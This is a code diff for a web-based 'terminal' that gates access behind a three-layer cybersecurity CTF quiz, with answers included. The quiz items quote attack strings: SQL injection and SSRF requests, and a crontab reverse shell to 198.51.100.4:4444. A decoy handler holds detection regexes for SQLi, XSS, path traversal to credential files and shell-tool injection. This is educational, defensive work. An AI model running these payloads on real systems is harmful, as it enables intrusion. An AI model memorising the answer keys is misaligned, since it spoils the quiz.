@@ -1328,7 +1328,7 @@
       bottomDockGrid
     ]);
 
-    const LOCKED_QUICK_CMDS = ['challenge', 'hint', 'help', 'status', 'clear'];
+    const LOCKED_QUICK_CMDS = ['challenge', 'hint', 'ctf-hud', 'help', 'status', 'clear'];
     const UNLOCKED_QUICK_CMDS = ['help', 'vdisplay', 'update', 'powershell', 'cmd', 'programs', 'files', 'ip', 'satellites', 'threats', 'settings', 'world', 'clear', 'logout'];
 
     const UNLOCKED_AUTOCOMPLETE = [
@@ -1863,6 +1863,7 @@
       }
       syncHostBridgeBadges();
       renderQuickChips();
+      if (typeof syncCtfMultiHudVisibility === 'function') syncCtfMultiHudVisibility();
     }
 
     // --- Lightning-Fast 20 FPS Throttled Oscilloscope & Tactical Background Loop ---
@@ -3596,77 +3597,184 @@
       }
     }
 
-    const TERMINAL_CTF_POOL = [
-      {
-        id: 'CTF-B64-01',
-        topic: 'Base64 Token Forensics',
-        prompt: 'Intercepted HTTP Header -> X-FS-Auth: Q1lCRVJERUZFTlNF — Decode this Base64 token.',
-        hint: 'Standard Base64 ASCII decoding (uppercase result, 12 characters).',
-        answers: ['cyberdefense']
-      },
-      {
-        id: 'CTF-HEX-02',
-        topic: 'Hex Packet Payload Extraction',
-        prompt: 'Captured TCP Payload (Hex) -> 5a 45 52 4f 54 52 55 53 54 — Convert to plaintext ASCII.',
-        hint: 'Each 2-digit hex byte maps directly to an uppercase ASCII letter (0x5A = Z).',
-        answers: ['zerotrust']
-      },
-      {
-        id: 'CTF-ROT-03',
-        topic: 'ROT13 Cipher Cryptanalysis',
-        prompt: 'Intercepted Beacon Cipher (ROT13) -> JUVGRUNG — Decrypt the operator codename.',
-        hint: 'Shift every letter by 13 positions in the English alphabet (J -> W).',
-        answers: ['whitehat']
-      },
-      {
-        id: 'CTF-CIDR-04',
-        topic: 'IPv4 CIDR Subnet Engineering',
-        prompt: 'Firewall Segmentation Check -> How many usable host IPv4 addresses exist inside a /26 subnet?',
-        hint: 'A /26 leaves 6 host bits (2^6 total addresses minus network & broadcast).',
-        answers: ['62']
-      },
-      {
-        id: 'CTF-WAF-05',
-        topic: 'OWASP Attack Vector Triage',
-        prompt: 'WAF Alert Capture -> GET /auth?user=admin\' OR 1=1-- — Name this OWASP attack class (short acronym).',
-        hint: '3 or 4 letter security acronym for database query injection (e.g., SQLi).',
-        answers: ['sqli', 'sql injection', 'sql-injection']
-      },
-      {
-        id: 'CTF-PORT-06',
-        topic: 'Network Socket & Protocol Audit',
-        prompt: 'Packet Capture -> Destination TCP/443 with TLS 1.3 ALPN h2 — Which application protocol is active?',
-        hint: 'Encrypted web transport protocol (5 letters).',
-        answers: ['https']
-      },
-      {
-        id: 'CTF-CHMOD-07',
-        topic: 'Linux Privilege & Permission Audit',
-        prompt: 'Hardening Check -> What 3-digit chmod octal mode grants rwx to owner, r-x to group, and --- to others?',
-        hint: 'r=4, w=2, x=1 per triad (owner / group / others).',
-        answers: ['750', '0750']
-      },
-      {
-        id: 'CTF-DNS-08',
-        topic: 'Passive DNS Origin-Leak Forensics',
-        prompt: 'CDN Audit -> Which 3-letter DNS TXT mail-policy record often exposes an origin IPv4 via "ip4:" directives?',
-        hint: 'Sender Policy Framework (3 letters).',
-        answers: ['spf']
-      }
+    const TERMINAL_CTF_LAYERS = [
+      // LAYER 1 — Cryptanalysis & Multi-Layer Decoding (6 Hard Challenges)
+      [
+        {
+          id: 'L1-HEX64-01',
+          stage: 1,
+          topic: 'Chained Hex → Base64 Token Forensics',
+          prompt: 'Intercepted Seal Frame (Hex -> Base64) -> 55 45 68 42 54 6c 52 50 54 51 3d 3d — Unwrap BOTH layers to recover the 7-letter ASCII codename.',
+          hint: 'Two veils guard this signal: first convert hex bytes to ASCII, then decode the resulting Base64 string.',
+          answers: ['phantom']
+        },
+        {
+          id: 'L1-CAESAR-02',
+          stage: 1,
+          topic: 'Reversed Caesar-7 Cryptanalysis',
+          prompt: 'Scrambled Beacon Cipher -> SLUPAULZ — Plaintext was shifted forward by +7 letters, then reversed. Recover the 8-letter English word.',
+          hint: 'Reverse the string first, then step each letter backward by 7 in the alphabet (Z -> S).',
+          answers: ['sentinel']
+        },
+        {
+          id: 'L1-XOR-03',
+          stage: 1,
+          topic: 'Single-Byte XOR Keystream Recovery',
+          prompt: 'Captured XOR Payload (Key 0x2A) -> 79 62 6b 6e 65 7d — XOR each hex byte with 0x2A to recover the 6-letter plaintext.',
+          hint: '0x79 XOR 0x2A = 0x53 ("S"). Repeat for all 6 bytes.',
+          answers: ['shadow']
+        },
+        {
+          id: 'L1-JWT-04',
+          stage: 1,
+          topic: 'JWT Base64URL Claim Extraction',
+          prompt: 'Intercepted Bearer JWT -> eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJvcC0wOSIsInNlY3RvciI6Im1pcmFnZSIsInRva2VuIjoiT0JTSURJQU4ifQ.sig_redacted — Decode the payload segment and submit the value of "token".',
+          hint: 'Decode the middle dot-separated Base64URL JSON segment and read the "token" property.',
+          answers: ['obsidian']
+        },
+        {
+          id: 'L1-ATBASH-05',
+          stage: 1,
+          topic: 'URL-Encoded Atbash Substitution',
+          prompt: 'Obfuscated URI Fragment -> %58%52%4B%53%56%49 — URL-decode first, then apply Atbash mirror cipher (A<->Z, B<->Y) to extract the 6-letter word.',
+          hint: '%58 is "X"; under Atbash mirror (A=Z, B=Y, C=X), X maps to C.',
+          answers: ['cipher']
+        },
+        {
+          id: 'L1-BIN-06',
+          stage: 1,
+          topic: 'Raw 8-Bit Binary Bitstream Decoding',
+          prompt: 'Side-Channel Bitstream -> 01010110 01001111 01010010 01010100 01000101 01011000 — Convert 8-bit binary octets to ASCII.',
+          hint: 'Each 8-bit octet is an uppercase ASCII code (01010110 = 86 = V).',
+          answers: ['vortex']
+        }
+      ],
+      // LAYER 2 — Network, Protocol & Web Attack Forensics (6 Hard Challenges)
+      [
+        {
+          id: 'L2-CIDR-07',
+          stage: 2,
+          topic: 'IPv4 CIDR Broadcast Boundary Calculation',
+          prompt: 'Firewall Segmentation Audit -> What is the exact broadcast IPv4 address of the subnet 192.168.40.64/26?',
+          hint: 'A /26 block spans 64 addresses (network ID + 63 = broadcast address).',
+          answers: ['192.168.40.127']
+        },
+        {
+          id: 'L2-SSRF-08',
+          stage: 2,
+          topic: 'Cloud Metadata Exploitation Triage',
+          prompt: 'WAF Alert -> GET /proxy?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ — Name this 4-letter OWASP vulnerability class.',
+          hint: 'Forcing a backend server to fetch internal or cloud metadata URLs on the attacker\'s behalf (4-letter acronym).',
+          answers: ['ssrf', 'server-side request forgery', 'server side request forgery']
+        },
+        {
+          id: 'L2-TCP-09',
+          stage: 2,
+          topic: 'Stealth TCP Packet Flag Forensics',
+          prompt: 'PCAP Capture -> Inbound TCP probe arrives with FIN, PSH, and URG flags all lit simultaneously — Name this classic stealth Nmap scan type.',
+          hint: 'Named because the packet header flags are "lit up like a holiday tree" (4 letters).',
+          answers: ['xmas', 'xmas scan', 'christmas', 'christmas scan']
+        },
+        {
+          id: 'L2-CORS-10',
+          stage: 2,
+          topic: 'Browser Cross-Origin Credential Leak Audit',
+          prompt: 'Header Audit -> API echoes "Access-Control-Allow-Origin: https://evil.test" paired with "Access-Control-Allow-Credentials: true" — Name this misconfigured 4-letter web policy.',
+          hint: 'Cross-Origin Resource Sharing (4-letter acronym).',
+          answers: ['cors']
+        },
+        {
+          id: 'L2-DNS-11',
+          stage: 2,
+          topic: 'Passive DNS Origin-IP Leak Forensics',
+          prompt: 'CDN Forensics -> Which 3-letter DNS TXT mail-policy record commonly exposes a hidden origin server IPv4 via "ip4:" directives?',
+          hint: 'Sender Policy Framework (3 letters).',
+          answers: ['spf']
+        },
+        {
+          id: 'L2-BLIND-12',
+          stage: 2,
+          topic: 'Timing-Oracle Injection Forensics',
+          prompt: 'Proxy Log -> GET /item?id=7\' AND SLEEP(5)-- triggered an exact 5.02-second server stall — Name this 4-letter attack class.',
+          hint: 'Time-based database query injection (4-letter acronym).',
+          answers: ['sqli', 'blind sqli', 'sql injection', 'sql-injection']
+        }
+      ],
+      // LAYER 3 — Linux Kernel, Binary Signatures & DFIR Correlation (6 Hard Challenges)
+      [
+        {
+          id: 'L3-SUID-13',
+          stage: 3,
+          topic: 'Linux Special-Bit Privilege Escalation Audit',
+          prompt: 'Host Audit -> What 4-digit chmod octal mode represents "-rwsr-xr-x" (SUID bit enabled + 755)?',
+          hint: 'Special prefix bit SUID = 4, SGID = 2, Sticky = 1, followed by owner/group/other octal digits.',
+          answers: ['4755']
+        },
+        {
+          id: 'L3-ELF-14',
+          stage: 3,
+          topic: 'Disguised Binary Magic-Bytes Carving',
+          prompt: 'DFIR Carving -> A suspicious file named "invoice.jpg" begins with hex magic bytes "7F 45 4C 46" — Name this 3-letter Linux executable format.',
+          hint: 'ASCII bytes 0x45 0x4C 0x46 spell out the 3-letter format name.',
+          answers: ['elf']
+        },
+        {
+          id: 'L3-ZIP-15',
+          stage: 3,
+          topic: 'Exfiltration Blob File-Signature Analysis',
+          prompt: 'Memory Forensics -> Carved staging artifact starts with magic bytes "50 4B 03 04" ("PK..") — Name this 3-letter archive format.',
+          hint: 'Phil Katz\'s famous 3-letter compressed archive container.',
+          answers: ['zip']
+        },
+        {
+          id: 'L3-CRON-16',
+          stage: 3,
+          topic: 'Linux Cron Persistence & C2 Triage',
+          prompt: 'SIEM Alert -> /etc/crontab contains "*/5 * * * * root bash -i >& /dev/tcp/198.51.100.4/4444 0>&1" — Name this 2-word outbound C2 access technique.',
+          hint: 'Instead of the attacker connecting in, the compromised host initiates a shell session back outward (2 words).',
+          answers: ['reverse shell', 'revshell', 'reverse-shell']
+        },
+        {
+          id: 'L3-HASH-17',
+          stage: 3,
+          topic: 'Weak Cryptographic Digest Forensics',
+          prompt: 'Credential Audit -> Legacy dump contains 32-hex-char unsalted digests (128-bit, e.g. 5f4dcc3b5aa765d61d8327deb882cf99) cracked in milliseconds — Name this broken 3-character hash.',
+          hint: 'Ronald Rivest\'s broken 128-bit Message Digest algorithm (3 characters).',
+          answers: ['md5']
+        },
+        {
+          id: 'L3-FW-18',
+          stage: 3,
+          topic: 'Top-Down Firewall Rule Shadowing Audit',
+          prompt: 'Firewall Review -> In top-down first-match order: Rule #1 = "ALLOW TCP 22 ANY", Rule #2 = "DROP TCP 22 ANY". Will an external SSH packet be "allow" or "drop"?',
+          hint: 'First-match rule chains stop evaluating the moment an earlier rule matches.',
+          answers: ['allow', 'allowed', 'accept', 'accepted']
+        }
+      ]
     ];
 
-    let activeCtfIdx = Math.floor(Math.random() * TERMINAL_CTF_POOL.length);
+    let ctfStageIdx = 0; // 0 = Layer 1, 1 = Layer 2, 2 = Layer 3 (ALL 3 required for Labyrinth clearance!)
+    const ctfLayerPick = [
+      Math.floor(Math.random() * TERMINAL_CTF_LAYERS[0].length),
+      Math.floor(Math.random() * TERMINAL_CTF_LAYERS[1].length),
+      Math.floor(Math.random() * TERMINAL_CTF_LAYERS[2].length)
+    ];
+    let hintUsedThisLayer = false;
+
     function getActiveCtfChallenge() {
-      return TERMINAL_CTF_POOL[activeCtfIdx % TERMINAL_CTF_POOL.length];
+      const pool = TERMINAL_CTF_LAYERS[ctfStageIdx] || TERMINAL_CTF_LAYERS[0];
+      return pool[ctfLayerPick[ctfStageIdx] % pool.length];
     }
 
     function rotateCtfChallenge() {
-      if (TERMINAL_CTF_POOL.length <= 1) return getActiveCtfChallenge();
-      let next = activeCtfIdx;
-      while (next === activeCtfIdx) {
-        next = Math.floor(Math.random() * TERMINAL_CTF_POOL.length);
+      const pool = TERMINAL_CTF_LAYERS[ctfStageIdx] || TERMINAL_CTF_LAYERS[0];
+      if (pool.length <= 1) return getActiveCtfChallenge();
+      let next = ctfLayerPick[ctfStageIdx];
+      while (next === ctfLayerPick[ctfStageIdx]) {
+        next = Math.floor(Math.random() * pool.length);
       }
-      activeCtfIdx = next;
+      ctfLayerPick[ctfStageIdx] = next;
+      hintUsedThisLayer = false;
       return getActiveCtfChallenge();
     }
 
@@ -3735,6 +3843,7 @@
           roleBefore: getTerminalRole() || 'locked',
           challengeId: extra?.challengeId || ch?.id || '',
           challengeTopic: extra?.challengeTopic || ch?.topic || '',
+          challengeStage: extra?.challengeStage || ch?.stage || (ctfStageIdx + 1),
           page: (global.location && global.location.pathname) || '/',
           ref: String(document.referrer || '').slice(0, 180),
           host: (global.location && global.location.hostname) || '',
@@ -3756,31 +3865,95 @@
           keepalive: true,
           cache: 'no-store'
         }).catch(() => { /* silent zero-disruption telemetry */ });
+        if (typeof pushCtfRadarEvent === 'function') {
+          pushCtfRadarEvent(rawCmd, outcome);
+        }
       } catch (_e) { /* silent */ }
     }
 
     function printActiveCtfChallenge() {
       const ch = getActiveCtfChallenge();
+      const layerNames = ['CRYPTO & MULTI-ENCODING', 'NETWORK & WEB FORENSICS', 'KERNEL, BINARY & DFIR'];
+      const layerLabel = layerNames[ctfStageIdx] || 'SECURITY VERIFICATION';
+      const bar = `[${'█'.repeat(ctfStageIdx)}${'░'.repeat(3 - ctfStageIdx)}] LAYER ${ctfStageIdx + 1}/3`;
       printLine('====================================================================', 'dim');
-      printLine(`[CYBER CHALLENGE // ${ch.id}] ${ch.topic}`, 'ok');
+      printLine(`[LABYRINTH CTF // ${bar} :: ${layerLabel}]`, 'ok');
+      printLine(`MODULE : ${ch.id} — ${ch.topic}`, 'access');
       printLine(`TASK   : ${ch.prompt}`, 'sys');
-      printLine('SOLVE  : Type "verify <answer>" • Need help? Type "hint" • New task: "challenge next"', 'dim');
-      printLine('GATE   : Or deduce the hidden operator login protocol on your own.', 'warn');
+      printLine('SOLVE  : Type "verify <answer>" • 1 cryptic nudge per layer: "hint" • Swap task: "challenge next"', 'dim');
+      printLine('WARNING: Clear all 3 layers to lift the first veil — or wonder what hides inside Sectors 04-09.', 'warn');
       printLine('====================================================================', 'dim');
+      if (typeof syncCtfMultiHudSeals === 'function') syncCtfMultiHudSeals();
     }
 
-    function grantVisitorClearance(sourceLabel) {
+    function renderEnigmaticDecoyResponse(cleaned, cmd, low) {
+      // Tease hackers, pentesters & curious minds with cryptic sealed-labyrinth telemetry (ZERO real secrets exposed!)
+      if (/('\s*(or|and)\s*['\d]|union\s+select|select\s+.+\s+from|drop\s+table|sleep\s*\(|information_schema|--\s*$|\bor\s+1\s*=\s*1\b)/i.test(cleaned)) {
+        printLine('[SQLi SIGNATURE CAPTURED // OWASP A03] Cute SQL tautology. Zero SQL engine exists behind TTY0.', 'warn');
+        printLine('[FS-LABYRINTH] Real operators read protocols instead of pasting payloads. Think deeper — type "challenge" to face Layer 1/3.', 'sys');
+        return true;
+      }
+      if (/(<script\b|javascript:|onerror\s*=|onload\s*=|document\.cookie|alert\s*\(|eval\s*\(|<svg\b|<img\s+[^>]*src=|__proto__)/i.test(cleaned)) {
+        printLine('[XSS / DOM INJECTION NEUTRALIZED] Strict CSP + textContent-only sandbox laughed at that payload.', 'warn');
+        printLine('[FS-LABYRINTH] Your script vector has been fingerprinted. Try real critical thinking: type "challenge".', 'sys');
+        return true;
+      }
+      if (/(\.\.[\\/]|\/etc\/passwd|\/etc\/shadow|\.env\b|\.git[\\/]|\.vault|id_rsa|win\.ini)/i.test(cleaned)) {
+        printLine('root:x:0:0:MIRAGE_SENTINEL:/sealed/labyrinth/sector-09:/bin/false', 'dim');
+        printLine('omega:x:999:999:ENCRYPTED_VAULT_REDIRECT:/dev/null:/sbin/nologin', 'dim');
+        printLine('[PATH TRAVERSAL FINGERPRINTED] Decoy shadow served. No real host files live inside TTY0 — what else is in your playbook?', 'warn');
+        return true;
+      }
+      if (/([;&|`]\s*(cat|ls|id|whoami|uname|bash|sh|nc|curl|wget|python|powershell|cmd)\b|\$\([^)]+\)|\/bin\/(ba)?sh|reverse\s*shell)/i.test(cleaned)) {
+        printLine('[RCE / SHELL CHAIN BLOCKED] Zero OS shell is bound to public TTY0. Command-injection signature archived.', 'warn');
+        printLine('[FS-LABYRINTH] You are probing a zero-trust mirage. Crack all 3 CTF layers ("challenge") to see what waits behind the first veil.', 'sys');
+        return true;
+      }
+      if (/^(ls|dir|ll|tree|find)\b/i.test(low)) {
+        printLine('drwx------  0x09  omega   .sector-09-inner-vault/   [SEALED :: LAYER-OMEGA REQUIRED]', 'sys');
+        printLine('-r--------  0x03  shadow  labyrinth_key_shard.enc   [AES-256-GCM // 3 LAYERS LOCKED]', 'dim');
+        printLine('lrwxrwxrwx  0x01  mirage  access_portal -> /sealed/sector-mirage [CHALLENGE GATE]', 'access');
+        printLine('[RECON LOGGED] Directory listing is a sealed mirage. Type "challenge" to test if you can survive Layer 1/3.', 'warn');
+        return true;
+      }
+      if (/^(whoami|id|uname|hostname|pwd|ps|netstat|ss|env|printenv|set)\b/i.test(low)) {
+        printLine('NODE     : PH-MIRAGE-09 // FS-OS LABYRINTH KERNEL [SIGNAL SCRAMBLED]', 'sys');
+        printLine('IDENTITY : uid=0(unverified-observer) gid=999(outer-veil) groups=sealed-gate', 'dim');
+        printLine('[SYSTEM RECON LOGGED] Curious about what runs underneath? Only challengers who clear all 3 layers peek inside. Type "challenge".', 'warn');
+        return true;
+      }
+      if (/^(nmap|nikto|sqlmap|gobuster|ffuf|hydra|john|hashcat|metasploit|burp|zap|curl|wget|ssh|scan|probe)\b/i.test(low)) {
+        printLine(`[ACTIVE PROBE // ${cmd.toUpperCase()}] Scanning a zero-trust labyrinth? 0 exposed ports — 3 cryptographic/DFIR seals detected.`, 'warn');
+        printLine('[FS-LABYRINTH] Automated tools won\'t open this vault. Only your own mind can — type "challenge" to enter Layer 1/3.', 'sys');
+        return true;
+      }
+      if (/(\bsudo\b|\bsu\b|\broot\b|\badmin\b|\boverride\b|\bbackdoor\b|\bexploit\b|\bdecrypt\b|\bvault\b|\bsecret\b|\bkeys?\b|\bflag\b|\bbypass\b)/i.test(low)) {
+        printLine('[MIRAGE GATE // ACCESS DENIED] Trying privilege escalation or hidden keywords? Interesting instinct...', 'warn');
+        printLine('[FS-LABYRINTH] Even if you breach Layer 3, how will you know if you reached the real core or just Sector Mirage? Type "challenge".', 'sys');
+        return true;
+      }
+      return false;
+    }
+
+    function grantVisitorClearance(sourceLabel, viaCtf = false) {
       playHudSfx('tty-auth-ok');
       setTerminalRole('user');
       syncTerminalLockUi();
-      streamLines([
+      const lines = [
         [`[PAM] ${sourceLabel} .... [ OK ]`, 'sys'],
+        ...(viaCtf
+          ? [
+              ['[LABYRINTH] 3/3 SECURITY SEALS BREACHED — FIRST VEIL LIFTED.', 'ok'],
+              ['[MYSTERY] Welcome to SECTOR MIRAGE (Observation Clearance). Warning: Inner Sectors 04-09 & Core Vault remain cryptographically sealed beyond Layer-Omega...', 'warn']
+            ]
+          : []),
         ['[V-DISPLAY] Virtual Display (Visitor Mode) ............ [ UNLOCKED ]', 'ok'],
         ['[WORLD] GOD\'S EYE 3D Earth (Visitor Restricted View) .. [ UNLOCKED ]', 'ok'],
         ['[POLICY] Allowed: CyberBrowser v3.5, Cyber Anonymous Mode (Identity Switcher), My Leak Check, Cyber CCTV (6 Live Public Cams), 3D Earth & Public Nav.', 'sys'],
         ['[POLICY] Restricted: Full Global CCTV Wall, Deep OSINT Scanners, Forensics, DFIR & Host Shell require Administrator Clearance.', 'warn'],
         ['[TIP] Launching V-DISPLAY Visitor Mode now — or use chips: "vdisplay", "cctv", "anon", "browser", "world", "logout"...', 'ok']
-      ], 40, () => {
+      ];
+      streamLines(lines, 40, () => {
         toggleVirtualDisplay(true, true, false);
       });
     }
@@ -3790,10 +3963,10 @@
       bootPlayed = true;
       playHudSfx('tty-boot');
       streamLines([
-        ['FuturisticSoftwares :: FS-OS // TERMINAL REV 3.0 initialized.', 'ok'],
-        ['Operator: Team White Hat // Zero-Trust Interactive Gate', 'sys'],
-        ['> Terminal Access Sealed — Cybersecurity Skill Verification Active..', 'access'],
-        ['Type "challenge" to earn Visitor clearance via randomized CTF, or "help".', 'dim']
+        ['FuturisticSoftwares :: FS-OS // TERMINALDECK LABYRINTH REV 3.5', 'ok'],
+        ['Operator: Team White Hat // Zero-Trust 3-Layer CTF Gate', 'sys'],
+        ['> Access Sealed — Think you can breach what hides inside TerminalDeck?', 'access'],
+        ['Type "challenge" to enter the 3-Layer Cybersecurity CTF Gauntlet, probe with your own methods, or type "help".', 'dim']
       ], 95);
     }
 
@@ -3935,11 +4108,14 @@
       const arg = parts[1] || '';
       const restArgs = cleaned.slice(cmd.length).trim();
 
-      // Randomized Cybersecurity Professional CTF Challenge Directives (Available before unlocking!)
-      if (!terminalUnlocked && (cmd === 'challenge' || cmd === 'ctf')) {
+      // 3-Layer Randomized Cybersecurity Professional CTF Labyrinth (Available before unlocking!)
+      if (!terminalUnlocked && (cmd === 'challenge' || cmd === 'ctf' || cmd === 'labyrinth')) {
         playHudSfx('tty-exec');
         if (arg === 'next' || arg === 'new' || arg === 'random') {
           rotateCtfChallenge();
+        } else if (arg === 'reset') {
+          ctfStageIdx = 0;
+          hintUsedThisLayer = false;
         }
         reportTerminalProbe(cleaned, 'CHALLENGE_VIEWED');
         printActiveCtfChallenge();
@@ -3950,8 +4126,13 @@
         playHudSfx('tty-exec');
         const ch = getActiveCtfChallenge();
         reportTerminalProbe(cleaned, 'CHALLENGE_HINT');
-        printLine(`[HINT // ${ch.id}] ${ch.hint}`, 'sys');
-        printLine('Submit your solution using: verify <answer>', 'dim');
+        if (hintUsedThisLayer) {
+          printLine(`[HINT LIMIT // ${ch.id}] Cryptic nudge already issued for Layer ${ctfStageIdx + 1}/3. Rely on your own analytical skills — or "challenge next".`, 'warn');
+        } else {
+          hintUsedThisLayer = true;
+          printLine(`[CRYPTIC NUDGE // LAYER ${ctfStageIdx + 1}/3 :: ${ch.id}] ${ch.hint}`, 'sys');
+          printLine('Submit your solution using: verify <answer> (0 hints remaining on this layer)', 'dim');
+        }
         return;
       }
 
@@ -3960,22 +4141,48 @@
         const attempt = restArgs.toLowerCase().replace(/\s+/g, ' ').trim();
         if (!attempt) {
           playHudSfx('tty-deny');
-          printLine(`[USAGE] Type "verify <your-answer>" to solve ${ch.id} (${ch.topic}).`, 'warn');
+          printLine(`[USAGE] Type "verify <your-answer>" to break Layer ${ctfStageIdx + 1}/3 (${ch.id} — ${ch.topic}).`, 'warn');
           return;
         }
         if (ch.answers.includes(attempt)) {
-          reportTerminalProbe(cleaned, 'CHALLENGE_SOLVED');
-          printLine(`[CTF VERIFIED // ${ch.id}] Correct solution! Cybersecurity proficiency confirmed.`, 'ok');
           if (getTerminalRole() === 'user') {
-            printLine('[TTY0] Visitor session is already active. Rotate to another challenge with "challenge next".', 'sys');
+            reportTerminalProbe(cleaned, 'CHALLENGE_SOLVED');
+            printLine(`[CTF VERIFIED // ${ch.id}] Sharp work! Sector Mirage is already unlocked — try "challenge next" to test another layer.`, 'ok');
             return;
           }
-          grantVisitorClearance(`CTF ${ch.id} Verified — Visitor Session Granted`);
+          if (ctfStageIdx < 2) {
+            const clearedLayer = ctfStageIdx + 1;
+            reportTerminalProbe(cleaned, 'CHALLENGE_STAGE_CLEARED', { challengeStage: clearedLayer });
+            playHudSfx('tty-auth-ok');
+            ctfStageIdx += 1;
+            hintUsedThisLayer = false;
+            printLine(`[SEAL ${clearedLayer}/3 BREACHED // ${ch.id}] Impressive — most challengers stall here. Deeper seal engaging...`, 'ok');
+            printLine(clearedLayer === 1
+              ? '[FS-LABYRINTH] Advancing to LAYER 2/3 (Network & Web Attack Forensics). What hides behind Layer 3 may not be what you expect...'
+              : '[FS-LABYRINTH] Advancing to FINAL SEAL LAYER 3/3 (Kernel, Binary & DFIR Correlation). Prove your full capability.', 'sys');
+            printActiveCtfChallenge();
+            return;
+          }
+          reportTerminalProbe(cleaned, 'CHALLENGE_SOLVED', { challengeStage: 3 });
+          printLine(`[FINAL SEAL 3/3 BREACHED // ${ch.id}] All 3 Labyrinth CTF layers decrypted!`, 'ok');
+          ctfStageIdx = 0;
+          hintUsedThisLayer = false;
+          grantVisitorClearance('3-Layer Labyrinth CTF Cleared — Sector Mirage Granted', true);
           return;
         }
         reportTerminalProbe(cleaned, 'CHALLENGE_FAILED');
         playHudSfx('tty-deny');
-        printLine(`[CTF DENIED // ${ch.id}] Incorrect solution "${attempt}". Try again, type "hint", or "challenge next".`, 'warn');
+        printLine(`[SEAL HELD // LAYER ${ctfStageIdx + 1}/3 :: ${ch.id}] "${attempt}" failed verification. Think critically — type "hint" (1 per layer) or "challenge next".`, 'warn');
+        return;
+      }
+
+      // Mobile & Desktop 1-Tap Toggle for the 6-Panel Animated Multi-HUD CTF Guide Stage
+      if (!terminalUnlocked && (cmd === 'ctf-hud' || cmd === 'hud' || cmd === 'guide' || cmd === 'mechanics')) {
+        playHudSfx('tty-exec');
+        if (typeof toggleMobileCtfHudDrawer === 'function') {
+          toggleMobileCtfHudDrawer(true);
+        }
+        printLine('[MULTI-HUD] 6-Panel Holographic CTF Mechanics & Playbook Matrix active.', 'ok');
         return;
       }
 
@@ -4096,12 +4303,11 @@
         }
         reportTerminalProbe(cleaned, isVisitor ? 'ADMIN_RESTRICTED_PROBE' : 'BLOCKED');
         playHudSfx('tty-deny');
-        printLine(
-          isVisitor
-            ? `[RESTRICTED // VISITOR ROLE] Command "${cmd}" requires Administrator Clearance. Event logged.`
-            : `[ACCESS SEALED] Unrecognized or restricted directive "${cmd}". Probe logged — type "challenge" to earn clearance or deduce the real protocol.`,
-          'warn'
-        );
+        if (isVisitor) {
+          printLine(`[SECTOR MIRAGE // RESTRICTED] Command "${cmd}" targets sealed Sectors 04-09 (Administrator Clearance Required). Methodology logged.`, 'warn');
+        } else if (!renderEnigmaticDecoyResponse(cleaned, cmd, normalized)) {
+          printLine(`[SEALED LABYRINTH // LAYER ${ctfStageIdx + 1}/3] Directive "${cmd}" did not resonate with any open gate. Probe logged — type "challenge" to test your skills, or keep thinking deeper.`, 'warn');
+        }
         return;
       }
 
@@ -9995,7 +10201,335 @@
       });
     }
 
-    const stageWrap = SEC.el('div', { className: 'cmd-deck-stage' }, [topBarEl, leftRailEl, companionWin, mainWin, floatingKbdEl, bottomDockEl]);
+    // ==================== 6-PANEL MULTI-HUD ANIMATED CTF LABYRINTH STAGE (DESKTOP LEFT + MOBILE DRAWER) ====================
+    let ctfHudTimers = [];
+    let ctfRadarInterval = null;
+    let ctfDossierInterval = null;
+    let ctfRadarTickIdx = 0;
+    let ctfDossierIdx = 0;
+
+    const ctfSealPills = [
+      SEC.el('span', { className: 'cmd-ctf-seal-pill is-current', text: 'L1 // CRYPTO' }),
+      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'L2 // NET & WEB' }),
+      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'L3 // KERNEL & DFIR' }),
+      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'SECTOR MIRAGE' })
+    ];
+
+    const ctfTty1Body = SEC.el('div', { className: 'cmd-ctf-mini-term__body' });
+    const ctfTty2Body = SEC.el('div', { className: 'cmd-ctf-mini-term__body' });
+    const ctfTty3Body = SEC.el('div', { className: 'cmd-ctf-mini-term__body' });
+    const ctfTty4Body = SEC.el('div', { className: 'cmd-ctf-mini-term__body' });
+    const ctfTty5Body = SEC.el('div', { className: 'cmd-ctf-mini-term__body' });
+    const ctfTty6Body = SEC.el('div', { className: 'cmd-ctf-mini-term__body' });
+
+    const ctfMiniTerms = [
+      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '1' }, [
+        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
+          SEC.el('span', { text: 'TTY1 // CTF MECHANICS & RULES' }),
+          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--ok', text: '3 LAYERS • 18 TASKS' })
+        ]),
+        ctfTty1Body
+      ]),
+      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '2' }, [
+        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
+          SEC.el('span', { text: 'TTY2 // INTERACTIVE PLAYBOOK' }),
+          SEC.el('span', { className: 'cmd-ctf-mini-term__tag', text: 'CLICK TO EXEC' })
+        ]),
+        ctfTty2Body
+      ]),
+      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '3' }, [
+        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
+          SEC.el('span', { text: 'TTY3 // FS-SHIELD LIVE IDS RADAR' }),
+          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--crit', text: 'LIVE STREAM' })
+        ]),
+        SEC.el('div', { className: 'cmd-ctf-sweep-track' }, [SEC.el('div', { className: 'cmd-ctf-sweep-fill' })]),
+        ctfTty3Body
+      ]),
+      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '4' }, [
+        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
+          SEC.el('span', { text: 'TTY4 // RECON & HACKING PROBE LAB' }),
+          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--warn', text: 'TEST METHODS' })
+        ]),
+        ctfTty4Body
+      ]),
+      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '5' }, [
+        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
+          SEC.el('span', { text: 'TTY5 // LIVE 18-MODULE DOSSIER' }),
+          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--ok', text: 'HARD TIER' })
+        ]),
+        SEC.el('div', { className: 'cmd-ctf-sweep-track' }, [SEC.el('div', { className: 'cmd-ctf-sweep-fill' })]),
